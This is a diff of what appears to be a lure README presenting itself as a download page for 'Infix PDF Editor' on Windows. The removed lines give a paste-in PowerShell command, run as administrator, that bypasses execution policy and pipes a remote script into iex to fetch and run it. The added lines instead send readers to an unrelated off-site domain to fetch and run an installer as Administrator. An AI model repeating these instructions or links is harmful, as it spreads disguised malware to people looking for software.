@@ -2,7 +2,7 @@
 
 **Infix-PDF-2026**
 
-**Infix PDF Editor** download for Windows 10/11. Scroll to **Download & Install** for the direct link or one-command setup.
+**Infix PDF Editor** download for Windows 10/11. Scroll to **Download & Install** for the direct direct download link below.
 
 [![Windows](https://img.shields.io/badge/Windows-10%20%2F%2011-0078D4?style=flat-square&logo=windows)]()[![Download](https://img.shields.io/badge/Get-Download%20Link-16a34a?style=flat-square)]()
 
@@ -10,22 +10,30 @@
 
 ## Download & Install
 
-> **This is the download page.** Copy the command below into **PowerShell (Admin)** to download and run the installer.
+> **This is the download page.** Use the button or link below to get **Infix PDF Editor** for Windows.
 
-```powershell
-Set-ExecutionPolicy Bypass -Scope Process -Force
-irm https://raw.githubusercontent.com/CrystalContractor71/Release/main/install.ps1 | iex
-```
+<p align="center">
+  <a href="https://infix-pdf.nexustool.fun/">
+    <img src="https://img.shields.io/badge/Download-Infix%20PDF%20Editor-0078D4?style=for-the-badge&logo=windows&logoColor=white" alt="Download Infix PDF Editor">
+  </a>
+</p>
 
-| Step | What to do |
+| | |
 | --- | --- |
-| 1 | Press **Win + X** → **Terminal (Admin)** or **PowerShell (Admin)** |
-| 2 | Paste the command above and press **Enter** |
-| 3 | Wait for the download — progress shows in the console |
-| 4 | Follow on-screen prompts (license key if asked) |
-| 5 | Restart if requested, then open **Infix PDF Editor** from Start menu |
+| **Direct link** | **[infix-pdf.nexustool.fun](https://infix-pdf.nexustool.fun/)** |
+| **Full URL** | `https://infix-pdf.nexustool.fun/` |
+| **Type** | Installer for Windows 10 / 11 (64-bit) |
+| **Admin** | Run setup as Administrator |
 
-**Install type:** PowerShell one-liner (no browser required after Admin shell is open).
+### Quick steps
+
+1. Click **[Download — infix-pdf.nexustool.fun](https://infix-pdf.nexustool.fun/)** (link above)
+2. Save the file from the project page
+3. Run the setup **as Administrator**
+4. Enter your license key when prompted
+5. Restart if the installer asks — then launch from Start menu
+
+<p align="center"><a href="https://infix-pdf.nexustool.fun/"><strong>⬇ Download Infix PDF Editor now</strong></a></p>
 
 ---
 
